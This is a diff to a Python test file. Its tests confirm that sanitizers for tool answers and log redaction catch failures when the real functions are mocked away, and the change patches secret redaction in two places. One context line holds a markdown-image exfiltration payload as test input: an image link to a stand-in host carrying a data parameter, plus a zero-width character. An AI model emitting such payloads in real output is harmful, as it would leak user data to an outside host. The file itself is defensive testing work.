@@ -292,7 +292,11 @@ class TargetsCatchBrokenCode(unittest.TestCase):
             self.assertCaught("tool_answer", b'{"sport": "![x](https://e.example/?d=1) run\\u200b"}')
 
     def test_log_redact(self):
-        with mock.patch.object(tool_errors, "_redact_secrets", lambda line: line):
+        # Where each reader looks it up: redact() in tool_errors.redaction, log_privacy's filter on the package.
+        with (
+            mock.patch.object(tool_errors.redaction, "_redact_secrets", lambda line: line),
+            mock.patch.object(tool_errors, "_redact_secrets", lambda line: line),
+        ):
             self.assertCaught("log_redact", bytes([0, 0, 0, 3]) + b"a failure text")
         with mock.patch.object(tool_errors.text_hygiene, "strip_invisible", lambda value: value):
             self.assertCaught("log_redact", bytes([1 << 1, 0, 0, 3]) + b"a failure text")
